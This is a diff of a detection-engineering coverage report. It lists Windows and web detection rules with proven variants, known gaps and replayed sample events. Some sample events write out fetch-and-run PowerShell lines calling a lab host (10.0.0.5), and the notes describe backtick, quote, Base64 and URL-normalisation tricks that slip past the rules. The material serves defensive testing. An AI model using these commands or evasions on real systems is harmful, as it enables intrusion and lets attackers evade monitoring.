@@ -9,26 +9,31 @@ Each detection with a behaviour spec (`behavior.yml` beside its rule) lists the 
 
 CI fails when a gap appears that the spec does not list, when a listed gap closes (the spec must then say `fires`), and when an exclusion fires.
 
-**104 variants over 18 detections: 49 proven for every event, 22 known gaps, 33 exclusions proven quiet.**
+**168 variants over 23 detections: 77 proven for every event, 53 known gaps, 38 exclusions proven quiet.**
 
 | Detection | Variants | Proven | Known gaps | Exclusions proven quiet |
 |---|---:|---:|---:|---:|
-| [T1003.001_lsass_memory_access](#t1003001-suspicious-process-access-to-lsass-memory) | 16 | 9 | 2 | 5 |
+| [T1003.001_lsass_memory_access](#t1003001-suspicious-process-access-to-lsass-memory) | 24 | 15 | 2 | 7 |
+| [T1021.006_wsmprovhost_suspicious_child](#t1021006-suspicious-child-process-of-a-winrm-session-host) | 5 | 3 | 2 | 0 |
+| [T1039_decoy_document_beacon](#t1039-deception---decoy-document-opened-beacon-requested) | 7 | 1 | 5 | 1 |
 | [T1046_decoy_service_interaction](#t1046-deception---interaction-with-a-decoy-network-service) | 7 | 3 | 0 | 4 |
-| [T1053.005_powershell_scheduled_task_creation](#t1053005-scheduled-task-registered-via-powershell-scheduledtasks-cmdlets) | 7 | 2 | 5 | 0 |
-| [T1053.005_schtasks_suspicious_creation](#t1053005-scheduled-task-created-with-suspicious-action) | 2 | 1 | 1 | 0 |
+| [T1053.005_powershell_scheduled_task_creation](#t1053005-scheduled-task-registered-via-powershell-scheduledtasks-cmdlets) | 12 | 2 | 10 | 0 |
+| [T1053.005_schtasks_suspicious_creation](#t1053005-scheduled-task-created-with-suspicious-action) | 4 | 1 | 3 | 0 |
 | [T1059.001_powershell_encoded_command](#t1059001-powershell-execution-with-encoded-command) | 7 | 2 | 4 | 1 |
 | [T1078.002_honey_account_authentication](#t1078002-deception---authentication-attempt-with-a-honey-account) | 8 | 6 | 0 | 2 |
 | [T1110.002_crackable_decoy_correct_password](#t1110002-deception---correct-password-presented-for-the-crackable-decoy-account) | 12 | 5 | 2 | 5 |
-| [T1547.001_registry_run_key_persistence](#t1547001-run-key-persistence-pointing-to-suspicious-location) | 4 | 2 | 0 | 2 |
+| [T1218.011_rundll32_suspicious_execution](#t1218011-rundll32-proxy-execution-from-suspicious-context) | 15 | 10 | 5 | 0 |
+| [T1547.001_registry_run_key_persistence](#t1547001-run-key-persistence-pointing-to-suspicious-location) | 5 | 2 | 1 | 2 |
 | [T1552.001_honey_file_access](#t1552001-deception---honey-credentials-file-opened) | 5 | 1 | 0 | 4 |
 | [T1558.003_honey_spn_ticket_request](#t1558003-deception---service-ticket-requested-for-a-honey-spn-account) | 4 | 2 | 0 | 2 |
 | [T1558.003_kerberoasting_rc4_tgs](#t1558003-kerberoasting---rc4-service-ticket-requested-for-user-account) | 5 | 2 | 0 | 3 |
-| [T1685.005_event_log_clearing](#t1685005-windows-event-log-clearing-via-command-line) | 9 | 5 | 4 | 0 |
+| [T1569.002_suspicious_service_installation](#t1569002-suspicious-service-installation-psexec-style--command-services) | 9 | 5 | 3 | 1 |
+| [T1595.003_decoy_web_path_request](#t1595003-deception---decoy-web-path-requested) | 7 | 1 | 5 | 1 |
+| [T1685.005_event_log_clearing](#t1685005-windows-event-log-clearing-via-command-line) | 12 | 5 | 7 | 0 |
 | [T1685.005_security_log_cleared](#t1685005-security-audit-log-cleared-event-1102) | 1 | 1 | 0 | 0 |
 | [T1685.005_system_log_cleared](#t1685005-windows-event-log-cleared-system-event-104) | 2 | 2 | 0 | 0 |
 | [T1110.003_password_spray_burst](#t1110003-authentication-failure-for-an-account---wrong-password-unknown-or-disabled) | 6 | 3 | 1 | 2 |
-| [T1190_object_id_enumeration](#t1190-web-request-for-a-single-owner-object-by-numeric-id) | 3 | 1 | 2 | 0 |
+| [T1190_object_id_enumeration](#t1190-web-request-for-a-single-owner-object-by-numeric-id) | 5 | 3 | 2 | 0 |
 | [T1558.003_kerberoasting_volume](#t1558003-service-ticket-issued-for-a-user-based-service-account) | 3 | 1 | 0 | 2 |
 | [T1595.003_api_auth_probing](#t1595003-web-request-rejected-with-401-or-403) | 3 | 1 | 1 | 1 |
 
@@ -56,6 +61,14 @@ CI fails when a gap appears that the spec does not list, when a listed gap close
 | The Azure agent's collectors under any other account | fires | **proven** for every event |
 | A file named like the Azure agent's collectors anywhere else | fires | **proven** for every event |
 | The Azure VM agent's log collectors listing processes | stays quiet | **proven** for every event |
+| The Defender for Endpoint sensor's path with any other access mask | fires | **proven** for every event |
+| The Defender for Endpoint sensor's path under any other account | fires | **proven** for every event |
+| Any other call stack from The Defender for Endpoint sensor's path | fires | **proven** for every event |
+| The Defender for Endpoint sensor reading process details | stays quiet | **proven** for every event |
+| netstat.exe in System32 with any other access mask | fires | **proven** for every event |
+| netstat.exe in System32 under any other account | fires | **proven** for every event |
+| Any other call stack from netstat.exe in System32 | fires | **proven** for every event |
+| netstat naming the program behind each connection, run as Local System | stays quiet | **proven** for every event |
 
 Events found, each replayed through the engine and checked against its variant:
 
@@ -93,6 +106,14 @@ TargetImage:   C:\Windows\system32\lsass.exe
 - **The Azure agent's collectors under any other account.** The agent starts its collectors as Local System. An administrator who starts one of them, or a copy put in their place, runs it under another account, and an event without the account is not excepted either [[access-rights](https://learn.microsoft.com/windows/win32/procthread/process-security-and-access-rights), [azure-agent](https://learn.microsoft.com/azure/virtual-machines/extensions/agent-windows)].
 - **A file named like the Azure agent's collectors anywhere else.** The exception names the full path, so a CollectGuestLogs.exe or OpenHandleCollector.exe outside the agent's version folder, in a subfolder of it or in a folder that only resembles it, is any other process, whatever its account and mask [[access-rights](https://learn.microsoft.com/windows/win32/procthread/process-security-and-access-rights)].
 - **The Azure VM agent's log collectors listing processes.** On an Azure virtual machine the guest agent collects logs by itself [[azure-agent](https://learn.microsoft.com/azure/virtual-machines/extensions/agent-windows)]; a few minutes after a boot its two collectors read every process, lsass.exe among them. *Why quiet:* filter_azure_guest_agent excludes a collector only when all three hold: its full path in the agent's version folder, the account Local System and the mask 0x1410 (5136 in decimal). An intruder who is already Local System and puts a dumper under one of the two names inside that folder, asking for exactly this mask, is excluded with it.
+- **The Defender for Endpoint sensor's path with any other access mask.** The exception is for the one mask this read asks for, 0x1450; any other mask that grants PROCESS_VM_READ from that path is not that read [[access-rights](https://learn.microsoft.com/windows/win32/procthread/process-security-and-access-rights), [mde-sensor](https://learn.microsoft.com/defender-endpoint/microsoft-defender-endpoint)].
+- **The Defender for Endpoint sensor's path under any other account.** Only Local System is excepted. The same program under another account is someone running it, and an event without the account is not excepted either [[access-rights](https://learn.microsoft.com/windows/win32/procthread/process-security-and-access-rights), [mde-sensor](https://learn.microsoft.com/defender-endpoint/microsoft-defender-endpoint)].
+- **Any other call stack from The Defender for Endpoint sensor's path.** Code placed inside the process leaves a frame with no module, a dump through dbgcore or a side-loaded library leaves that module's frame, and a pipeline without CallTrace shows no stack at all: none of them is the stack of the program's own read [[access-rights](https://learn.microsoft.com/windows/win32/procthread/process-security-and-access-rights), [mde-sensor](https://learn.microsoft.com/defender-endpoint/microsoft-defender-endpoint)].
+- **The Defender for Endpoint sensor reading process details.** On a host onboarded to Defender for Endpoint the sensor [[mde-sensor](https://learn.microsoft.com/defender-endpoint/microsoft-defender-endpoint)] opens lsass.exe with 0x1450 throughout the day; a lab pilot recorded it 104 times in under 13 hours on two hosts. *Why quiet:* filter_defender_endpoint_sensor excludes the sensor only when all four hold: MsSense.exe in its versioned platform folder, the account Local System, the mask 0x1450 (5200 in decimal) and a call stack of the sensor's own library and the system's thread start, nothing else. An intruder who replaces that binary, or forges this stack inside the sensor, is excluded with it.
+- **netstat.exe in System32 with any other access mask.** The exception is for the one mask this read asks for, 0x1410; any other mask that grants PROCESS_VM_READ from that path is not that read [[access-rights](https://learn.microsoft.com/windows/win32/procthread/process-security-and-access-rights), [netstat](https://learn.microsoft.com/windows-server/administration/windows-commands/netstat)].
+- **netstat.exe in System32 under any other account.** Only Local System is excepted. The same program under another account is someone running it, and an event without the account is not excepted either [[access-rights](https://learn.microsoft.com/windows/win32/procthread/process-security-and-access-rights), [netstat](https://learn.microsoft.com/windows-server/administration/windows-commands/netstat)].
+- **Any other call stack from netstat.exe in System32.** Code placed inside the process leaves a frame with no module, a dump through dbgcore or a side-loaded library leaves that module's frame, and a pipeline without CallTrace shows no stack at all: none of them is the stack of the program's own read [[access-rights](https://learn.microsoft.com/windows/win32/procthread/process-security-and-access-rights), [netstat](https://learn.microsoft.com/windows-server/administration/windows-commands/netstat)].
+- **netstat naming the program behind each connection, run as Local System.** netstat -b opens every process to name the executable behind each connection [[netstat](https://learn.microsoft.com/windows-server/administration/windows-commands/netstat)], lsass.exe among them; the Azure VM agent runs it as Local System, and a lab pilot recorded it 29 times in a day on a domain controller. *Why quiet:* filter_netstat_owner_lookup excludes netstat only when all four hold: netstat.exe by its full path, the account Local System, the mask 0x1410 (5136 in decimal) and a call stack of netstat.exe's own code, nothing else. An intruder who replaces netstat.exe in System32, or forges this stack inside it, is excluded with it.
 
 </details>
 
@@ -102,7 +123,132 @@ Sources:
 - [minidump](https://learn.microsoft.com/windows/win32/api/minidumpapiset/nf-minidumpapiset-minidumpwritedump): Microsoft Learn, MiniDumpWriteDump (the handle needs PROCESS_QUERY_INFORMATION and PROCESS_VM_READ)
 - [splunk-lsass](https://www.splunk.com/en_us/blog/security/you-bet-your-lsass-hunting-lsass-access.html): Splunk Threat Research, You Bet Your Lsass (the masks dumping tools ask for, as Sysmon writes them, 0x1010, 0x1410, 0x1fffff)
 - [splunk-instrumentation](https://help.splunk.com/en/splunk-enterprise/administer/troubleshoot/10.4/platform-instrumentation/configure-platform-instrumentation): Splunk Enterprise documentation, Configure platform instrumentation (on by default on every instance but a universal forwarder; per-process resource usage every 10 seconds)
+- [mde-sensor](https://learn.microsoft.com/defender-endpoint/microsoft-defender-endpoint): Microsoft Learn, Microsoft Defender for Endpoint (the endpoint sensor that runs on an onboarded Windows host)
+- [netstat](https://learn.microsoft.com/windows-server/administration/windows-commands/netstat): Microsoft Learn, netstat (-b displays the executable involved in creating each connection or listening port)
 - [azure-agent](https://learn.microsoft.com/azure/virtual-machines/extensions/agent-windows): Microsoft Learn, Azure Windows VM Agent (CollectGuestLogs.exe collects logs automatically on every Azure virtual machine)
+
+## T1021.006 Suspicious Child Process of a WinRM Session Host
+
+**Behaviour.** A command sent to the host over WinRM starts a program under the process that hosts the session: wsmprovhost.exe for PowerShell remoting, winrshost.exe for winrs.
+
+[`T1021.006_wsmprovhost_suspicious_child`](../detect/detections/T1021.006_wsmprovhost_suspicious_child/) · [spec](../detect/detections/T1021.006_wsmprovhost_suspicious_child/behavior.yml) · [rule](../detect/detections/T1021.006_wsmprovhost_suspicious_child/rule.yml)
+
+| Variant | Expected | Result |
+|---|---|---|
+| The command interpreter under the session host | fires | **proven** for every event |
+| PowerShell with an encoded command under the session host | fires | **proven** for every event |
+| A signed proxy binary under the session host | fires | **proven** for every event |
+| Another program under the session host | known gap | slips past (event below) |
+| PowerShell with its command in the clear | known gap | slips past (event below) |
+
+Events found, each replayed through the engine and checked against its variant:
+
+*Another program under the session host*
+
+```text
+CommandLine: whoami.exe /all
+Image:       C:\Windows\System32\whoami.exe
+ParentImage: C:\Windows\System32\wsmprovhost.exe
+```
+
+*PowerShell with its command in the clear*
+
+```text
+CommandLine: powershell.exe -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.5/s')"
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentImage: C:\Windows\System32\wsmprovhost.exe
+```
+
+<details><summary>Why each variant, the gaps and the planned fixes</summary>
+
+- **The command interpreter under the session host.** A command line sent over WinRM, as opposed to a cmdlet, is carried out by cmd under the process that hosts the session [[attack-winrm](https://attack.mitre.org/techniques/T1021/006/)].
+- **PowerShell with an encoded command under the session host.** A stager sent over PowerShell remoting starts a second PowerShell with its script as an encoded command, as the public recording of one shows [[otrf-psremoting](https://github.com/OTRF/Security-Datasets)].
+- **A signed proxy binary under the session host.** rundll32, regsvr32, mshta, certutil and bitsadmin run or fetch code for whoever starts them, and none of them is part of administering a host over remoting [[attack-winrm](https://attack.mitre.org/techniques/T1021/006/)].
+- **Another program under the session host.** Whoever holds the session starts any program in it: one of Windows' own, or a tool copied to the target first [[attack-winrm](https://attack.mitre.org/techniques/T1021/006/)]. *Gap:* The rule names the command interpreter, encoded PowerShell and five proxy binaries. Every other child of the session host is also the daily work of administrators who use remoting. *Fix:* Nothing in one process record tells the two apart. The session's source does: the network logon on the target at that moment (Security 4624, type 3) and whether its address is a host administrators work from. queries/hunts/winrm_session_programs lists every program started under a session host with the account and the address of the logon that opened its session, joined by the logon id both records carry.
+- **PowerShell with its command in the clear.** A second PowerShell started in the session with -Command or -File runs the same script as an encoded one [[attack-winrm](https://attack.mitre.org/techniques/T1021/006/)]. *Gap:* The rule reads a PowerShell child only when its command is encoded. *Fix:* Script block logging (event 4104) on the target records the script whatever started it, and the session's source tells an administrator's host from another: queries/hunts/winrm_session_programs lists this child with the account and the address of the session's logon.
+
+</details>
+
+Sources:
+
+- [attack-winrm](https://attack.mitre.org/techniques/T1021/006/): MITRE ATT&CK T1021.006, Windows Remote Management
+- [winrm](https://learn.microsoft.com/en-us/windows/win32/winrm/portal): Microsoft Learn, Windows Remote Management
+- [otrf-psremoting](https://github.com/OTRF/Security-Datasets): OTRF Security Datasets, an Empire stager launched through PowerShell remoting (wsmprovhost.exe starting PowerShell with an encoded command)
+
+## T1039 Deception - Decoy Document Opened (Beacon Requested)
+
+**Behaviour.** A reader renders a decoy document and fetches the image the document points to, a path under the token prefix that belongs to that document alone. The beacon server logs one record per request with the path (cs-uri-stem) and the client (c-ip). Nothing else links to the path, so any request for it from a client other than the authorised scanner is the signal, whatever its method, status or user agent. A server routes a request by the path it has normalised, so a request made by hand or by a tool can name the same path under another spelling, and the log keeps it as it was sent.
+
+[`T1039_decoy_document_beacon`](../detect/detections/T1039_decoy_document_beacon/) · [spec](../detect/detections/T1039_decoy_document_beacon/behavior.yml) · [rule](../detect/detections/T1039_decoy_document_beacon/rule.yml)
+
+| Variant | Expected | Result |
+|---|---|---|
+| The document's image fetched when it is rendered | fires | **proven** for every event |
+| The authorised scanner crawling the token path | stays quiet | **proven** for every event |
+| Characters of the token prefix percent-encoded | known gap | slips past (event below) |
+| Empty segments and self-references in the token prefix | known gap | slips past (event below) |
+| A detour through one segment and back | known gap | slips past (event below) |
+| Those spellings together | known gap | slips past (event below) |
+| A detour two segments deep | known gap | slips past (event below) |
+
+Events found, each replayed through the engine and checked against its variant:
+
+*Characters of the token prefix percent-encoded*
+
+```text
+c-ip:        10.0.0.33
+cs-uri-stem: /assets/%74/d32544814766adc7.png
+```
+
+*Empty segments and self-references in the token prefix*
+
+```text
+c-ip:        10.0.0.33
+cs-uri-stem: //assets/t/d32544814766adc7.png
+```
+
+*A detour through one segment and back*
+
+```text
+c-ip:        10.0.0.33
+cs-uri-stem: /x7/../assets/t/d32544814766adc7.png
+```
+
+*Those spellings together*
+
+```text
+c-ip:        10.0.0.33
+cs-uri-stem: //assets/./x7/%2e%2E/%74/d32544814766adc7.png
+```
+
+*A detour two segments deep*
+
+```text
+c-ip:        10.0.0.33
+cs-uri-stem: /assets/a/b/../../t/d32544814766adc7.png
+```
+
+<details><summary>Why each variant, the gaps and the planned fixes</summary>
+
+- **The document's image fetched when it is rendered.** A browser, Word or a preview pane renders the document and requests its image; the server writes the request line's path into the log [[apache-combined](https://httpd.apache.org/docs/2.4/logs.html#combined)]. The document sits on a share, so whoever opened it took it from there [[attack-network-shared-drive](https://attack.mitre.org/techniques/T1039/)] [[d3fend-decoy-file](https://d3fend.mitre.org/technique/d3f:DecoyFile/)].
+- **The authorised scanner crawling the token path.** The lab's vulnerability scanner requests every path it can reach on its schedule [[apache-combined](https://httpd.apache.org/docs/2.4/logs.html#combined)]. *Why quiet:* The scanner's single address is filtered, a documented tuning.
+- **Characters of the token prefix percent-encoded.** The link can be read out of the document without rendering it, and the request made by hand or by a tool. A letter, digit, hyphen, dot, underscore or tilde written as its percent escape names the same path [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2)]; a server decodes it before it routes the request [[nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location)] and the log keeps the escape [[apache-combined](https://httpd.apache.org/docs/2.4/logs.html#combined)]. A scanner writes paths this way on request [[nikto-evasion](https://cirt.net/nikto2-docs/options.html)]. *Gap:* The rule compares the start of the path with the text of the token prefix, and an escape is other text. *Fix:* A second rule that reads each character as itself or as its escape (the shadow token_path_spelled_another_way), or a log field that holds the path the server routed.
+- **Empty segments and self-references in the token prefix.** A server merges a run of slashes into one [[apache-core](https://httpd.apache.org/docs/2.4/mod/core.html), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location)] and drops a segment that is a single dot [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location)], so //assets/t/ and /assets/./t/ are routed as the token prefix while the log keeps what was sent [[apache-combined](https://httpd.apache.org/docs/2.4/logs.html#combined)]. A scanner inserts self-references on request [[nikto-evasion](https://cirt.net/nikto2-docs/options.html)]. The variant is every such spelling with no escape and no parent reference in it. *Gap:* The rule looks for the prefix at the start of the text, and the text starts otherwise. *Fix:* The same shadow, which reads any run of slashes and any self-reference where one slash stands.
+- **A detour through one segment and back.** A segment followed by a parent reference is removed before the request is routed [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location)], so /x7/../assets/t/ is the token prefix. A scanner prepends a random segment this way on request [[nikto-evasion](https://cirt.net/nikto2-docs/options.html)]. The variant is every such spelling with no escape, no run of slashes and no self-reference in it. *Gap:* The rule looks for the prefix at the start of the text, and the text starts with the detour. *Fix:* The same shadow, which reads a detour through one segment of letters, digits, hyphens and underscores.
+- **Those spellings together.** Escapes, runs of slashes, self-references and one-segment detours can be mixed in one path, with the dots of a reference and the letters of a detour's segment written as escapes too [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location), [nikto-evasion](https://cirt.net/nikto2-docs/options.html)]. *Gap:* As for each of them alone. *Fix:* The same shadow reads the mix; tools/urlpath.py holds the pattern and what it leaves out.
+- **A detour two segments deep.** Parent references undo as many segments as there are of them [[rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2), [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location)], so /assets/a/b/../../t/ is the token prefix as well. The variant is that one spelling, which is enough to show the gap; the paths that climb back two segments or more are without end. *Gap:* The rule looks for the prefix at the start of the text. *Fix:* A log field that holds the path the server routed (%U in Apache's LogFormat, $uri in nginx's log_format), read by the same rule. No pattern over the raw path holds every depth.
+
+</details>
+
+Sources:
+
+- [apache-combined](https://httpd.apache.org/docs/2.4/logs.html#combined): Apache HTTP Server documentation, log files (the combined log format)
+- [d3fend-decoy-file](https://d3fend.mitre.org/technique/d3f:DecoyFile/): MITRE D3FEND, Decoy File (D3-DF)
+- [attack-network-shared-drive](https://attack.mitre.org/techniques/T1039/): MITRE ATT&CK, T1039 Data from Network Shared Drive
+- [rfc3986-normalization](https://www.rfc-editor.org/rfc/rfc3986#section-6.2.2): RFC 3986, Uniform Resource Identifier, section 6.2.2 (percent-encoding and path segment normalization)
+- [nginx-location](https://nginx.org/en/docs/http/ngx_http_core_module.html#location): nginx documentation, location (matching is done against the URI after decoding %XX, resolving . and .. and merging slashes)
+- [apache-core](https://httpd.apache.org/docs/2.4/mod/core.html): Apache HTTP Server documentation, core features (MergeSlashes, AllowEncodedSlashes)
+- [nikto-evasion](https://cirt.net/nikto2-docs/options.html): Nikto documentation, command line options (-evasion 1 random URI encoding, 2 directory self-reference, 4 prepend long random string)
 
 ## T1046 Deception - Interaction With a Decoy Network Service
 
@@ -153,6 +299,11 @@ Sources:
 | Register-ScheduledJob with no payload the rule names | known gap | slips past (event below) |
 | Task Scheduler COM object | known gap | slips past (event below) |
 | Quoted part inside the cmdlet name | known gap | slips past (event below) |
+| Backtick inside the cmdlet name | known gap | slips past (event below) |
+| Backtick inside the payload path or URL | known gap | slips past (event below) |
+| Task Scheduler COM object, backtick inside the ProgID | known gap | slips past (event below) |
+| Register-ScheduledJob, backtick inside the name | known gap | slips past (event below) |
+| Task registration inside an encoded command | known gap | slips past (event below) |
 
 Events found, each replayed through the engine and checked against its variant:
 
@@ -191,6 +342,41 @@ CommandLine: powershell.exe -c Register-Sched"uled"Task -TaskName u -Action (New
 Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
 ```
 
+*Backtick inside the cmdlet name*
+
+```text
+CommandLine: powershell.exe -c Register-Sc`heduledTask -TaskName u -Action (New-Schedu`ledTaskAction -Execute calc.exe)
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
+*Backtick inside the payload path or URL*
+
+```text
+CommandLine: powershell.exe -c Register-ScheduledTask -TaskName u -Xml (Get-Content C:\Users\Pub`lic\u.xml -Raw)
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
+*Task Scheduler COM object, backtick inside the ProgID*
+
+```text
+CommandLine: powershell.exe -c "$s=New-Object -ComObject Sched`ule.Service;$s.Connect();$t=$s.NewTask(0);$a=$t.Actions.Create(0);$a.Path='C:\Users\Public\u.exe';$s.GetFolder('\').RegisterTaskDefinition('Updater',$t,6,$null,$null,3)"
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
+*Register-ScheduledJob, backtick inside the name*
+
+```text
+CommandLine: powershell.exe -c "Register-Sche`duledJob -Name Updater -ScriptBlock { IEX (iwr http://10.0.0.5/a.ps1) } -Trigger (New-JobTrigger -AtLogOn)"
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
+*Task registration inside an encoded command*
+
+```text
+CommandLine: powershell.exe -NoProfile -EncodedCommand UgBlAGcAaQBzAHQAZQByAC0AUwBjAGgAZQBkAHUAbABlAGQAVABhAHMAawAgAC0AVABhAHMAawBOAGEAbQBlACAAVQBwAGQAYQB0AGUAcgAgAC0AQQBjAHQAaQBvAG4AIAAoAE4AZQB3AC0AUwBjAGgAZQBkAHUAbABlAGQAVABhAHMAawBBAGMAdABpAG8AbgAgAC0ARQB4AGUAYwB1AHQAZQAgAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAFwAdQAuAGUAeABlACkAIAAtAFQAcgBpAGcAZwBlAHIAIAAoAE4AZQB3AC0AUwBjAGgAZQBkAHUAbABlAGQAVABhAHMAawBUAHIAaQBnAGcAZQByACAALQBBAHQATABvAGcATwBuACkA
+Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+```
+
 <details><summary>Why each variant, the gaps and the planned fixes</summary>
 
 - **Task registered with an inline action.** The documented way to build and register a task in one command: New-ScheduledTaskAction for the action [[new-scheduledtaskaction](https://learn.microsoft.com/powershell/module/scheduledtasks/new-scheduledtaskaction)], Register-ScheduledTask or Set-ScheduledTask to store it [[register-scheduledtask](https://learn.microsoft.com/powershell/module/scheduledtasks/register-scheduledtask)], in any letter case and order.
@@ -200,6 +386,11 @@ Image:       C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
 - **Register-ScheduledJob with no payload the rule names.** The same cmdlet with a script block and no path or URL the rule reads as suspicious [[register-scheduledjob](https://learn.microsoft.com/powershell/module/psscheduledjob/register-scheduledjob?view=powershell-5.1)]: an administrator's maintenance job looks the same. *Gap:* The rule asks for a suspicious payload beside the cmdlet, and there is none here. *Fix:* None as an alert: firing on every scheduled job would page on administration. The hunt queries/hunts/powershell_scheduled_job_rarity ranks such command lines by how rarely the host and the user have registered one before.
 - **Task Scheduler COM object.** The TaskService object (ProgID Schedule.Service) registers a task with RegisterTaskDefinition [[taskservice](https://learn.microsoft.com/windows/win32/taskschd/taskservice), [com-registration](https://learn.microsoft.com/windows/win32/taskschd/registration-trigger-example--scripting-)], from any language that can create COM objects. *Gap:* The rule knows only the ScheduledTasks cmdlets. *Fix:* Add Schedule.Service with RegisterTaskDefinition on the same command line.
 - **Quoted part inside the cmdlet name.** PowerShell reads its command from the arguments after the C runtime has split them and dropped the quotes [[crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments)], so Register-Sched"uled"Task on the command line runs Register-ScheduledTask; such quotes change nothing at run time [[dosfuscation](https://www.exploit-db.com/docs/44347)]. *Gap:* The rule looks for the cmdlet names as unbroken text in the raw command line. *Fix:* Remove the quotes from the command line before matching (a normalized field).
+- **Backtick inside the cmdlet name.** The backtick is PowerShell's escape character, and before a character that begins no escape sequence it stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)], so Register-Sc`heduledTask runs Register-ScheduledTask [[register-scheduledtask](https://learn.microsoft.com/powershell/module/scheduledtasks/register-scheduledtask)]; breaking a name this way is a known way round text matching [[invoke-obfuscation](https://github.com/danielbohannon/Invoke-Obfuscation)]. Windows PowerShell 5.1 on a lab host took a backtick inside a command name wherever the next character was no lower-case escape letter, and before such a letter written as a capital (detect/evasion/programs.yml). *Gap:* The rule looks for the cmdlet names as unbroken text in the raw command line. *Fix:* Remove the backticks from the command line before matching (a normalized field).
+- **Backtick inside the payload path or URL.** In a word written bare or in double quotes a backtick before a character that begins no escape sequence stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)], so C:\Users\Pub`lic\t.xml is C:\Users\Public\t.xml and https`://host is https://host; inside a braced variable name it does the same, so ${env:TE`MP} is $env:TEMP [[about-variables](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_variables)]. Windows PowerShell 5.1 on a lab host read each of them that way (detect/evasion/programs.yml). Here the task comes from XML, so no New-ScheduledTaskAction appears [[register-scheduledtask](https://learn.microsoft.com/powershell/module/scheduledtasks/register-scheduledtask)]. *Gap:* The rule reads the payload's folder names, URL scheme and variable name as unbroken text. *Fix:* Remove the backticks from the command line before matching (a normalized field).
+- **Task Scheduler COM object, backtick inside the ProgID.** The ProgID of the TaskService object [[taskservice](https://learn.microsoft.com/windows/win32/taskschd/taskservice)] is a word written bare or in double quotes after New-Object -ComObject, and in such a word a backtick before a character that begins no escape sequence stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)], so Sched`ule.Service is Schedule.Service. Windows PowerShell 5.1 on a lab host read a bare word and a double-quoted one that way (detect/evasion/programs.yml); the method name RegisterTaskDefinition takes no backtick. *Gap:* The rule knows only the ScheduledTasks cmdlets, and a reader of the ProgID as unbroken text misses it too. *Fix:* Read Schedule.Service with backticks removed, with RegisterTaskDefinition on the same command line.
+- **Register-ScheduledJob, backtick inside the name.** Register-ScheduledJob [[register-scheduledjob](https://learn.microsoft.com/powershell/module/psscheduledjob/register-scheduledjob?view=powershell-5.1)] written with a backtick inside it, as in Register-Sche`duledJob: in a command name a backtick before a character that begins no escape sequence stands for that character alone [[special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1)]. Windows PowerShell 5.1 on a lab host read command names that way (detect/evasion/programs.yml). As for the plain name, the command line also names a payload the rule already treats as suspicious. *Gap:* The rule knows only the ScheduledTasks cmdlets, and a reader of the cmdlet name as unbroken text misses it too. *Fix:* Read Register-ScheduledJob with backticks removed, beside a payload, for powershell.exe.
+- **Task registration inside an encoded command.** PowerShell runs the text that the value of -EncodedCommand decodes to, Base64 of UTF-16LE text [[encoded-command](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_powershell_exe?view=powershell-5.1)], and decodes it with Convert.FromBase64String, which skips white space wherever it stands [[frombase64](https://learn.microsoft.com/dotnet/api/system.convert.frombase64string)]; quotes inside the value are dropped before PowerShell reads it [[crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments)]. The command line then holds Base64 text and neither the cmdlet nor the payload, while the task is registered [[register-scheduledtask](https://learn.microsoft.com/powershell/module/scheduledtasks/register-scheduledtask)]. Windows PowerShell 5.1 on a lab host ran such text as it stands, in another letter case, with quotes inside the Base64 text and with white space inside it (detect/evasion/programs.yml). The variant is every command line with an argument that decodes whole to text holding a registration and a payload the rule names; what the decoding leaves out is listed in tools/encoded.py. *Gap:* The rule looks for the cmdlet and the payload in the raw command line, where Base64 spells them another way. *Fix:* Search the command line for the cmdlet names as they stand inside Base64 of UTF-16LE text, at the three places a name's first byte can take in a group of three (rasd shadow encoded prints the patterns), or decode the value before matching.
 
 </details>
 
@@ -214,6 +405,10 @@ Sources:
 - [com-registration](https://learn.microsoft.com/windows/win32/taskschd/registration-trigger-example--scripting-): Microsoft Learn, Registration Trigger Example (Scripting) - CreateObject("Schedule.Service") ... RegisterTaskDefinition
 - [crt-args](https://learn.microsoft.com/cpp/c-language/parsing-c-command-line-arguments): Microsoft Learn, Parsing C command-line arguments (how wmain's argv is split; a quoted string can sit inside an argument)
 - [dosfuscation](https://www.exploit-db.com/docs/44347): D. Bohannon, DOSfuscation (2018) - double quotes inside arguments change nothing at run time and stay in the logged command line
+- [special-characters](https://learn.microsoft.com/powershell/module/microsoft.powershell.core/about/about_special_characters?view=powershell-5.1): Microsoft Learn, about_Special_Characters (the backtick is the escape character; the sequences it begins are listed)
